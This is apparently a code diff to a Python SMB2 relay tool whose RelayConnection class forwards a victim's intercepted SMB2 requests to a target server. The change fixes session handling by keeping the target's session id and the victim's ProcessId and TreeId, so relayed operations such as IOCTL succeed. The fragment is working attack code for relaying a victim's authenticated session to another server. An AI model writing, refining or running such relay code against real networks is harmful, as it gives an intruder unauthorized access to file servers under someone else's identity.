@@ -250,8 +250,13 @@ class RelayConnection:
         """Forward victim request body to target under a fresh request header
         (echo target msgids), then return target's response SMB2 packet."""
         msgid = struct.unpack("<Q", data[24:32])[0]
-        req = (smb2_header(0, struct.unpack("<H", data[12:14])[0], msgid,
-                           flags=0) + data[64:])
+        # responses pass through untouched, so the victim holds the TARGET's
+        # session id -- forward it verbatim (sid=0 breaks IOCTL etc. server-side)
+        session = struct.unpack("<Q", data[40:48])[0]
+        hdr = bytearray(smb2_header(0, struct.unpack("<H", data[12:14])[0],
+                                    msgid, session, flags=0))
+        hdr[32:40] = data[32:40]      # keep victim's ProcessId + TreeId
+        req = bytes(hdr) + data[64:]
         await self._t_send(req)
         resp = await self._t_recv()
         # echo the victim's msgid back; the target's header (flags incl.
@@ -296,6 +301,7 @@ async def serve(bind_ip, ports, handler_factory, peers):
             print("[*] connection from %s:%d" % peer)
             stream = NbssStream(r, w)
             try:
+                # handler_factory is sync: it returns run(); () -> coroutine
                 await handler_factory(stream, peer)()
             except Exception as e:
                 if os.environ.get("R2R_DEBUG"):
